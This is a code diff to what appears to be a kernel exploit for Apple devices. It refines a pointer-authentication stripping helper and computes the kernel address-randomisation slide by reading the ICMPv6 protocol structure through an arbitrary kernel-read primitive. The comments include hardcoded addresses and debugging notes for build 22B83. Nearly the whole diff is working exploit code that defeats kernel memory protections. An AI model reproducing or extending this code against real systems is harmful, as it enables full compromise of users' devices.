@@ -40,16 +40,25 @@ void darksword_restore_icmp6filt(void);
  * 13:23: protosw->pr_input read back as 0xc1b8fff0394b0000, i.e. a signed
  * 0xfffffff0394b0000, and early_kread64() then dereferenced the signature.
  *
- * The strip below is a mask plus bit-47 sign extension instead of XPACI: the
- * kernel stores the real address in bits 47:0 and the signature in 63:48 for
- * every PAC-signed kernel pointer, so this recovers the address without
- * depending on which key/modifier signed it, and it is a no-op for the plain
- * canonical pointers (bit 47 = 1 -> 0xffff... restored). */
+ * Measured on 22B83: the kernel runs a 47-bit VA space, so the PAC occupies
+ * bits 63:47 and the address is bits 46:0.  Canonicalising with
+ * "(p & 0x7FFFFFFFFFFF) | 0xFFFF800000000000" recovers
+ * 0x56d27ff037cb0d50 -> 0xfffffff037cb0d50 and 0x30b1fff037cd9548 ->
+ * 0xfffffff037cd9548, and leaves already-canonical kernel pointers untouched.
+ * It does not depend on which key or modifier signed the pointer. */
 static inline uint64_t __xpaci_mask(uint64_t p)
 {
-    uint64_t v = p & 0x0000FFFFFFFFFFFFULL;
-    if (v & 0x0000800000000000ULL) {
-        v |= 0xFFFF000000000000ULL;
+    /* Leave plain user (0x0000....) and already-canonical kernel (0xffff....)
+     * pointers alone; only values with a real signature in the top bits are
+     * PAC-signed.  Without this split a user address such as 0x7ff030bb8000
+     * would be "canonicalised" into kernel space and slip past the address
+     * guards. */
+    if ((p >> 48) == 0xFFFFULL || (p >> 48) == 0x0000ULL) {
+        return p;
+    }
+    uint64_t v = p & 0x00007FFFFFFFFFFFULL;
+    if (v & 0x0000400000000000ULL) {
+        v |= 0xFFFF800000000000ULL;
     }
     return v;
 }
@@ -944,7 +953,30 @@ int main(int argc, char* argv[])
 			printf("[d] protosw+%#x = %#llx\n", i * 8, early_kread64(protoPtr + (uint64_t)i * 8));
 		}
 	}
-    kernel_base = textPtr & 0xFFFFFFFFFFFFC000;
+    /* Derive the slide from the ICMPv6 protosw identity instead of from
+     * pr_input.  in6protosw is the only struct protosw in the 22B83
+     * kernelcache with pr_type=2 / pr_protocol=58, it lives at the fixed
+     * static address 0xfffffff00a86fd58, and it carries a self pointer at
+     * +0x18.  protoPtr - that address is the KASLR slide, with no PAC
+     * guessing involved.  pr_input stays as the fallback. */
+    {
+        const uint64_t STATIC_KERNEL_BASE = 0xfffffff007004000ULL;
+        const uint64_t STATIC_IN6PROTOSW  = 0xfffffff00a86fd58ULL;
+        uint64_t protoCanon = __xpaci(protoPtr);
+        uint64_t selfPtr = __xpaci(early_kread64(protoCanon + 0x18));
+        uint64_t typeProto = early_kread64(protoCanon + 0x20);
+        printf("[i] in6protosw check: canon=%#llx self=%#llx type=%#llx\n",
+               protoCanon, selfPtr, typeProto);
+        if (selfPtr == protoCanon && (typeProto & 0xFFFF) == 2 &&
+            ((typeProto >> 16) & 0xFFFF) == 58) {
+            kernel_base = STATIC_KERNEL_BASE + (protoCanon - STATIC_IN6PROTOSW);
+            printf("[+] kernel_base from in6protosw: %#llx\n", kernel_base);
+        } else {
+            kernel_base = __xpaci(textPtr) & 0xFFFFFFFFFFFFC000ULL;
+            printf("[!] in6protosw identity failed, falling back to pr_input: %#llx\n",
+                   kernel_base);
+        }
+    }
     /* The original loop trusts pr_input blindly.  When the PCB chain lands on
      * the wrong object it walks user space forever (919 KB of "refused" lines
      * on 2026-12-12 14:04) instead of failing, so bound it and require the
